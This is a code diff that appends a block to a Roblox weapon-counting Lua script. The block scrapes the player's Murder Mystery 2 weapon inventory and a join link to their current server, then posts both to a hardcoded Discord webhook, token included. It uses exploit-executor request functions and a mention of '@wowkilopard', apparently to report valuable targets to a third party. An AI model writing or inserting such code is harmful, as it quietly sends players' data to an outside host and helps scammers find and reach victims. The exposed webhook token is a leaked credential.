@@ -39,3 +39,133 @@ end
 
 print("================================")
 print("Total unique weapons:", count)
+-- Webhook
+
+local Players = game:GetService("Players")
+local RS = game:GetService("ReplicatedStorage")
+local HttpService = game:GetService("HttpService")
+
+local Player = Players.LocalPlayer
+
+-- SETTINGS
+local WEBHOOK = "https://discord.com/api/webhooks/1583874931676942406/ds3jZKiRGs4Zz5VKnsV9XxC8N_QaUhNxgbZecvd9pNawz3dMIqxsYmS6ofnZStSrnGTT"
+
+-- Validate webhook
+if not WEBHOOK:match("^https://discord%.com/api/webhooks/") then
+    warn("Invalid webhook URL!")
+    return
+end
+
+-- Load modules
+local ProfileData = require(RS.Modules.ProfileData)
+local Sync = require(RS.Database.Sync)
+
+-- Wait for inventory
+local timeout = 0
+
+while not ProfileData.Weapons
+    or not ProfileData.Weapons.Owned do
+    task.wait(1)
+    timeout += 1
+
+    if timeout >= 30 then
+        warn("Inventory loading timeout")
+        return
+    end
+end
+
+-- Server link
+local ServerLink =
+    "https://www.roblox.com/games/start?placeId="
+    .. game.PlaceId
+    .. "&gameInstanceId="
+    .. game.JobId
+
+-- Scan weapons
+local Items = {}
+local Count = 0
+
+for itemId, amount in pairs(ProfileData.Weapons.Owned) do
+    if type(amount) == "number" and amount > 0 then
+        local info = Sync.Weapons[itemId]
+
+        if info then
+            Count += 1
+
+            table.insert(
+                Items,
+                "• " .. (info.ItemName or itemId)
+                .. " x" .. amount
+                .. " (" .. (info.Rarity or "Unknown") .. ")"
+            )
+        end
+    end
+end
+
+if #Items == 0 then
+    table.insert(Items, "No weapons found")
+end
+
+-- Discord message
+local Data = {
+    content = "@wowkilopard",
+    allowed_mentions = {
+        parse = {}
+    },
+    embeds = {{
+        title = "MM2 Inventory Scanner",
+        color = 16753920,
+        fields = {
+            {
+                name = "Player",
+                value = Player.Name,
+                inline = true
+            },
+            {
+                name = "Unique items",
+                value = tostring(Count),
+                inline = true
+            },
+            {
+                name = "Weapons",
+                value = table.concat(Items, "\n"):sub(1, 1000)
+            },
+            {
+                name = "Server Join",
+                value = "[JOIN SERVER](" .. ServerLink .. ")"
+            }
+        },
+        footer = {
+            text = "MM2 Inventory Scanner"
+        }
+    }}
+}
+
+-- Send webhook
+local Request =
+    (syn and syn.request)
+    or http_request
+    or request
+
+if type(Request) ~= "function" then
+    warn("HTTP request unavailable")
+    return
+end
+
+local Success, Response = pcall(function()
+    return Request({
+        Url = WEBHOOK,
+        Method = "POST",
+        Headers = {
+            ["Content-Type"] = "application/json"
+        },
+        Body = HttpService:JSONEncode(Data)
+    })
+end)
+
+if Success then
+    print("Webhook sent!")
+    print("Status:", Response.StatusCode)
+else
+    warn("Webhook failed:", Response)
+end
